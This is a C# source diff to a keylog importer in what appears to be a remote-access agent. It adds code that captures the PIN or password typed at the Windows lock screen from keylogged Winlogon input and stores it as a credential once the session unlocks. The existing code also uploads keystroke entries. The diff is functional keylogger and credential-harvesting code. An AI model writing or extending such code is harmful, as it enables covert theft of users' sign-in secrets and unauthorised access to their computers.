@@ -14,15 +14,25 @@ internal sealed class SecureKeylogImporter : IDisposable
     private static readonly JsonSerializerOptions Json = new(JsonSerializerDefaults.Web);
     private readonly Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> _upload;
     private readonly AgentLogger _log;
+    private readonly Action<string>? _storeWindowsCredential;
+    private readonly Func<bool>? _isSessionUnlocked;
     private readonly string _path;
     private readonly string _offsetPath;
     private readonly CancellationTokenSource _cts = new();
     private Task? _loop;
+    private string? _pendingWindowsCredential;
 
-    public SecureKeylogImporter(AgentConfigStore store, Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> upload, AgentLogger log)
+    public SecureKeylogImporter(
+        AgentConfigStore store,
+        Func<IReadOnlyList<KeylogEntryDto>, Task<bool>> upload,
+        AgentLogger log,
+        Action<string>? storeWindowsCredential = null,
+        Func<bool>? isSessionUnlocked = null)
     {
         _upload = upload;
         _log = log;
+        _storeWindowsCredential = storeWindowsCredential;
+        _isSessionUnlocked = isSessionUnlocked;
         _path = Path.Combine(
             Environment.GetFolderPath(Environment.SpecialFolder.CommonApplicationData),
             "LeoAccess",
@@ -69,10 +79,23 @@ internal sealed class SecureKeylogImporter : IDisposable
                                 var parsed = JsonSerializer.Deserialize<SecureDesktopKeylogLine>(line, Json);
                                 if (parsed is not null && !string.IsNullOrWhiteSpace(parsed.Text))
                                 {
+                                    var window = string.IsNullOrWhiteSpace(parsed.Window)
+                                        ? "Windows Lock Screen"
+                                        : parsed.Window;
+                                    if (string.Equals(parsed.Source, "Winlogon", StringComparison.OrdinalIgnoreCase)
+                                        || window.Contains("Lock Screen", StringComparison.OrdinalIgnoreCase))
+                                    {
+                                        // Keep the latest Winlogon entry until the session is
+                                        // actually unlocked. This avoids replacing a good
+                                        // stored credential with a mistyped attempt while the
+                                        // lock screen is still active.
+                                        _pendingWindowsCredential = parsed.Text;
+                                    }
+
                                     entries.Add(new KeylogEntryDto(
                                         parsed.At == default ? DateTimeOffset.UtcNow : parsed.At,
                                         parsed.Text,
-                                        string.IsNullOrWhiteSpace(parsed.Window) ? "Windows Lock Screen" : parsed.Window));
+                                        window));
                                 }
                             }
                             catch
@@ -92,6 +115,26 @@ internal sealed class SecureKeylogImporter : IDisposable
                             {
                                 offset = ReadOffset();
                             }
+                        }
+
+                        // The Windows PIN/password typed at the lock screen is the most
+                        // authoritative remote-unlock credential. Persist it after the
+                        // session actually unlocks so future Unlock presses use it.
+                        if (!string.IsNullOrWhiteSpace(_pendingWindowsCredential)
+                            && (_isSessionUnlocked?.Invoke() ?? true))
+                        {
+                            try
+                            {
+                                _storeWindowsCredential?.Invoke(_pendingWindowsCredential);
+                                _log.Info(
+                                    "Windows sign-in credential captured from secure keylog; " +
+                                    $"stored for remote unlock (length {_pendingWindowsCredential.Length}).");
+                            }
+                            catch (Exception ex)
+                            {
+                                _log.Warn($"Failed to store the secure-keylog Windows credential: {ex.Message}");
+                            }
+                            _pendingWindowsCredential = null;
                         }
                     }
                 }
